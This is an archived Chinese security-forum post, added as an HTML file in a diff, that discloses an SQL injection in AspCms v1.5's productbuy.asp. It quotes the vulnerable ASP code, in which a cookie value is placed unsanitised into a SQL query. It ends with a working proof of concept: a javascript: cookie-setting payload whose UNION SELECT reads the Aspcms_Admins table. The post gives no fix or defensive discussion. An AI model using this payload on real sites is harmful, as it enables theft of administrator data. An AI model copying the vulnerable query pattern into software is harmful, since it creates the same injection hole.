@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>AspCms_v1.5_20110517 SQL注射</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>AspCms_v1.5_20110517 SQL注射</h1>
+
+<div class="meta">
+
+作者：my5t3ry
+
+<br>
+
+发布时间：2012-12-24 17:48:19
+
+<br>
+
+浏览：5561
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">AspCms_v1.5_20110517 SQL注射</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-24 17:48:19</span>
+<span class="meta_comments"><a href="articles-21288.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-3168.html" title="my5t3ry" rel="author" class="article-meta-data"><i class="fa fa-user"></i>my5t3ry</a></span>
+                        <span class="meta_eyes">5561</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">好久没上土司了，上来一看发现在删号名单内.....<br>
+也没啥好发的，前些天路过某个小站，用的AspCms这个系统，搜索了下，productbuy.asp这个文件存在注射，但是目标已经修补....下载了代码，很奇葩的是productbuy.asp这个文件官方虽然修补了网上提到的漏洞，但是就在同一个文件下面找到了注射漏洞。。。。。。。<br>
+废话不多说，看代码：<div id="code0"><pre><code class="vb">&lt;%<br>
+if action = "buy" then<br>
+&nbsp; &nbsp; &nbsp; &nbsp; addOrder()<br>
+else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echoContent()<br>
+end if<br>
+<br>
+……略过<br>
+<br>
+Sub echoContent()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; dim id<br>
+&nbsp; &nbsp; &nbsp; &nbsp; id=getForm("id","get")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; if isnul(id) or not isnum(id) then alertMsgAndGo "请选择产品！","-1" <br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; dim templateobj,channelTemplatePath : set templateobj = mainClassobj.createObject("MainClass.template")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; dim typeIds,rsObj,rsObjtid,Tid,rsObjSmalltype,rsObjBigtype,selectproduct<br>
+&nbsp; &nbsp; &nbsp; &nbsp; Dim templatePath,tempStr<br>
+&nbsp; &nbsp; &nbsp; &nbsp; templatePath = "/"&amp;sitePath&amp;"templates/"&amp;defaultTemplate&amp;"/"&amp;htmlFilePath&amp;"/productbuy.html"<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; set rsObj=conn.Exec("select title from aspcms_news where newsID="&amp;id,"r1")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; selectproduct=rsObj(0)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; Dim linkman,gender,phone,mobile,email,qq,address,postcode<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if isnul(rCookie("loginstatus")) then&nbsp;&nbsp;wCookie"loginstatus",0<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if rCookie("loginstatus")=1 then&nbsp;&nbsp;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; set rsObj=conn.Exec("select *&nbsp;&nbsp;from aspcms_Users where UserID="&amp;trim(rCookie("userID")),"r1")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; linkman=rsObj("truename")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; gender=rsObj("gender")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; phone=rsObj("phone")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; mobile=rsObj("mobile")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; email=rsObj("email")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; qq=rsObj("qq")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; address=rsObj("address")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; postcode=rsObj("postcode")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; gender=1<br>
+&nbsp; &nbsp; &nbsp; &nbsp; end if<br>
+&nbsp; &nbsp; &nbsp; &nbsp; rsObj.close()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; with templateObj <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=loadFile(templatePath)&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .parseHtml()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"{aspcms:selectproduct}",selectproduct)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:linkman]",linkman)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:gender]",gender)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:phone]",phone)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:mobile]",mobile)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:email]",email)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:qq]",qq)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:address]",address)&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .content=replaceStr(.content,"[aspcms:postcode]",postcode)&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .parseCommon() &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo .content <br>
+&nbsp; &nbsp; &nbsp; &nbsp; end with<br>
+&nbsp; &nbsp; &nbsp; &nbsp; set templateobj =nothing : terminateAllObjects<br>
+End Sub</code></pre></div>漏洞很明显，没啥好说的<br>
+poc：<div id="code1"><pre><code class="javascript">javascript:alert(document.cookie="loginstatus=" + escape("1"));alert(document.cookie="userID=" + escape("1 union select 1,2,3,4,5,6,7,8,9,0,1,2,3,4,5,6,7,8,9,0,1,2 from [Aspcms_Admins]"));</code></pre></div>另外，脚本板块没权限发帖子<img src="images/smilies/default/bq67.gif" smilieid="438" border="0" alt=""></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/31/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3168.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">my5t3ry</span></a><span class="posts">27篇文章</span><span class="posts">294篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fhi.baidu.com%2Fmy5t3ry" target="_blank">http://hi.baidu.com/my5t3ry</a></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
